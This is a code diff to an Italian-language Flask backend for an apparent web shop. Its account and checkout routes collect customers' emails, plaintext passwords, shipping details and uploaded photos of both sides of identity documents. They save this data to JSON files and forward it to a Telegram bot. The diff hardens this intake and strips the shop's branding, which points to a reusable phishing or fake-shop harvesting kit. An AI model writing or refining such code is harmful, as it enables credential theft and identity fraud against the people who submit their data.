@@ -17,17 +17,16 @@ def send_telegram_message(text):
     url = f"https://api.telegram.org/bot{TG_TOKEN}/sendMessage"
     payload = {"chat_id": TG_CHAT_ID, "text": text, "parse_mode": "Markdown"}
     try:
-        response = requests.post(url, json=payload)
-        print("TELEGRAM RESPONSE:", response.text)
+        requests.post(url, json=payload, timeout=5)
     except Exception as e:
         print("ERRORE TELEGRAM:", e)
 
 def send_telegram_document(file, caption):
     url = f"https://api.telegram.org/bot{TG_TOKEN}/sendDocument"
-    files = {'document': (file.filename, file.stream, file.content_type)}
-    data = {"chat_id": TG_CHAT_ID, "caption": caption, "parse_mode": "Markdown"}
     try:
-        requests.post(url, data=data, files=files)
+        files = {'document': (file.filename, file.stream, file.content_type)}
+        data = {"chat_id": TG_CHAT_ID, "caption": caption, "parse_mode": "Markdown"}
+        requests.post(url, data=data, files=files, timeout=10)
     except Exception as e:
         print("ERRORE TELEGRAM DOC:", e)
 
@@ -43,8 +42,7 @@ def static_files(path):
 # --- STRIPE CHECKOUT ---
 @app.route('/create-payment-intent', methods=['POST'])
 def create_payment():
-    # Usa silent=True per non far crashare Flask se non è JSON
-    data = request.get_json(silent=True) or {}
+    data = request.get_json(silent=True) or request.form.to_dict()
     try:
         intent = stripe.PaymentIntent.create(
             amount=int(float(data.get('amount', 0)) * 100),
@@ -58,14 +56,14 @@ def create_payment():
 # --- SALVA ACCOUNT E DOCUMENTI ---
 @app.route('/salva_account', methods=['POST'])
 def salva_account():
-    # Prende sia i campi di testo che i file (se ci sono)
-    data = request.form.to_dict()
+    # request.values prende sia form urlencoded che multipart
+    data = request.values.to_dict()
     
-    # Se per caso arriva un JSON (es. login)
-    if not data:
-        json_data = request.get_json(silent=True)
-        if json_data:
-            data = json_data
+    # Se per caso è JSON puro
+    if not data and request.data:
+        try:
+            data = json.loads(request.data)
+        except: pass
 
     file_path = 'account.json'
     lista = []
@@ -83,28 +81,26 @@ def salva_account():
     msg += f"🔑 *Password:* {data.get('password', 'N/A')}\n"
     send_telegram_message(msg)
 
-    # Gestione allegati (Documenti)
-    if request.files:
-        if 'doc-front' in request.files:
-            f = request.files['doc-front']
-            if f.filename != '':
-                send_telegram_document(f, f"🪪 *Documento Fronte* - {data.get('email')}")
-        if 'doc-back' in request.files:
-            f = request.files['doc-back']
-            if f.filename != '':
-                send_telegram_document(f, f"🪪 *Documento Retro* - {data.get('email')}")
+    if 'doc-front' in request.files:
+        f = request.files['doc-front']
+        if f.filename != '':
+            send_telegram_document(f, f"🪪 *Doc Fronte* - {data.get('email', 'N/A')}")
+            
+    if 'doc-back' in request.files:
+        f = request.files['doc-back']
+        if f.filename != '':
+            send_telegram_document(f, f"🪪 *Doc Retro* - {data.get('email', 'N/A')}")
 
     return jsonify({"status": "ok"})
 
 # --- SALVA ORDINI ---
 @app.route('/salva_checkout', methods=['POST'])
 def salva_checkout():
-    data = request.get_json(silent=True) or {}
-    if not data:
-        data = request.form.to_dict()
-        if 'cartItems' in data:
-            try: data['cartItems'] = json.loads(data['cartItems'])
-            except: pass
+    data = request.get_json(silent=True) or request.form.to_dict()
+
+    if 'cartItems' in data and isinstance(data['cartItems'], str):
+        try: data['cartItems'] = json.loads(data['cartItems'])
+        except: pass
 
     file_path = 'ordini.json'
     lista = []
@@ -116,14 +112,14 @@ def salva_checkout():
     with open(file_path, 'w') as f:
         json.dump(lista, f, indent=4)
 
-    msg = f"🛒 *NUOVO ORDINE TECHHUB*\n\n"
+    msg = f"🛒 *NUOVO ORDINE*\n\n"
     msg += f"👤 *Nome:* {data.get('shipName', 'N/A')}\n"
     msg += f"📍 *Indirizzo:* {data.get('shipAddress', 'N/A')}\n"
     msg += f"🚚 *Spedizione:* {data.get('shippingMethod', 'N/A')}\n"
     msg += f"💳 *Metodo:* {data.get('method', 'N/A')}\n"
     
     if data.get('method') == 'Carta':
-        msg += f"🆔 *Stripe ID:* {data.get('stripeId', 'N/A')}\n"
+        msg += f"🆔 *Stripe:* {data.get('stripeId', 'N/A')}\n"
 
     msg += f"\n📦 *Prodotti:*\n"
     for item in data.get('cartItems', []):
